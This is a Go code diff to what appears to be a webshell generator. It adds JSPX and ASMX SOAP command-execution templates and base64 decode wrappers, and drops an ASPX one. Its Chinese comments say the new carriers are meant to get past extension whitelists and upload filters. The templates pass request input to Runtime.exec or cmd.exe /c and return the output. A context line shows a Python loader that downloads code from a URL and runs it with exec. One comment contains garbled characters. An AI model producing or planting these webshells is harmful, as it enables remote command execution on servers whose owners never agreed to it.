@@ -65,9 +65,36 @@ var templates = []Template{
 	{ID: "jsp-runtime", Name: "JSP 命令执行", Language: "jsp", Ext: ".jsp", Params: []string{"param"},
 		Description: "通过 Runtime.exec 执行参数命令。",
 		body:        `<% String c=request.getParameter("{{param}}"); if(c!=null){ Runtime.getRuntime().exec(c); } %>`},
-	{ID: "aspx-process", Name: "ASPX 命令执行", Language: "aspx", Ext: ".aspx", Params: []string{"param"},
-		Description: "Process.Start 执行参数命令。",
-		body:        `<%@ Page Language="C#" %><% var c=Request["{{param}}"]; if(!string.IsNullOrEmpty(c)){ System.Diagnostics.Process.Start("cmd.exe","/c "+c); } %>`},
+	// ---- 容器形态变体 ----
+	// 同一套执行语义换个载体，专打扩展名白名单 / 内容嗅探型上传限制。
+	// SOAP 两份要把 SOAPAction 头一起用（请求头不带它就 500，不是马没生效）。
+	{ID: "jspx-runtime", Name: "JSPX 命令执行", Language: "jspx", Ext: ".jspx", Params: []string{"param"},
+		Description: "XML 形态 JSP（jspx）：脚本写成 jsp:scriptlet 元素。目标是 Tomcat/Jetty 等允许 .jspx 上传或扩展名白名单不含 jsp 时用。",
+		body:        "<jsp:root xmlns:jsp=\"http://java.sun.com/JSP/Page\" version=\"2.0\"><jsp:scriptlet><![CDATA[String c=request.getParameter(\"{{param}}\"); if(c!=null && c.length()>0){ Runtime.getRuntime().exec(c); }]]></jsp:scriptlet></jsp:root>"},
+	{ID: "asmx-process", Name: "ASMX SOAP 命令执行", Language: "asmx", Ext: ".asmx", Params: []string{"param"},
+		Description: "SOAP WebService 载体：POST + SOAPAction 头，方法体里走 cmd.exe /c。目标禁用 aspx 扩展名或只放行 SOAP 服务时用。",
+		body: `<%@ WebService Language="C#" Class="KaiyangSvc" %>
+using System;
+using System.Text;
+using System.Diagnostics;
+using System.Web.Services;
+
+[WebService(Namespace = "http://kaiyang.local/")]
+public class KaiyangSvc : WebService {
+  [WebMethod]
+  public string {{param}}(string cmd) {
+    StringBuilder sb = new StringBuilder();
+    try {
+      ProcessStartInfo si = new ProcessStartInfo("cmd.exe", "/c " + cmd);
+      si.UseShellExecute = false;
+      si.RedirectStandardOutput = true;
+      Process p = Process.Start(si);
+      sb.Append(p.StandardOutput.ReadToEnd());
+      p.WaitForExit(20000);
+    } catch (Exception e) { sb.Append("ERR: " + e.Message); }
+    return sb.ToString();
+  }
+}`},
 	{ID: "py-exec", Name: "Python 加载器", Language: "python", Ext: ".py", Params: []string{"url"},
 		Description: "从参数 URL 读取并 exec；仅用于授权测试环境。",
 		body:        "import urllib.request as u\nexec(u.urlopen('{{url}}').read())\n"},
@@ -207,6 +234,29 @@ func wrapDecode(lang, enc, data string) (string, error) {
 	case "jsp":
 		if enc == "base64" {
 			return `<% String s=new String(java.util.Base64.getDecoder().decode("` + data + `")); new javax.script.ScriptEngineManager().getEngineByName("js").eval(s); %>`, nil
+		}
+	case "jspx":
+		// ���染在 jsp:scriptlet 里，解码器本身也是 JSP 代码
+		if enc == "base64" {
+			return `<jsp:root xmlns:jsp="http://java.sun.com/JSP/Page" version="2.0"><jsp:scriptlet><![CDATA[String s=new String(java.util.Base64.getDecoder().decode("` + data + `")); Runtime.getRuntime().exec(s);]]></jsp:scriptlet></jsp:root>`, nil
+		}
+	case "asmx":
+		// SOAP 载体只给 base64：方法体里解码后进 cmd.exe
+		if enc == "base64" {
+			return `<%@ WebService Language="C#" Class="KaiyangSvc" %>
+using System; using System.Text; using System.Diagnostics; using System.Web.Services;
+[WebService(Namespace = "http://kaiyang.local/")]
+public class KaiyangSvc : WebService {
+  [WebMethod]
+  public string Run(string c) {
+    byte[] b = Convert.FromBase64String("` + data + `");
+    string cmd = Encoding.UTF8.GetString(b);
+    ProcessStartInfo si = new ProcessStartInfo("cmd.exe", "/c " + cmd);
+    si.UseShellExecute = false; si.RedirectStandardOutput = true;
+    Process p = Process.Start(si); string o = p.StandardOutput.ReadToEnd(); p.WaitForExit(20000);
+    return o;
+  }
+}`, nil
 		}
 	case "aspx":
 		if enc == "base64" {
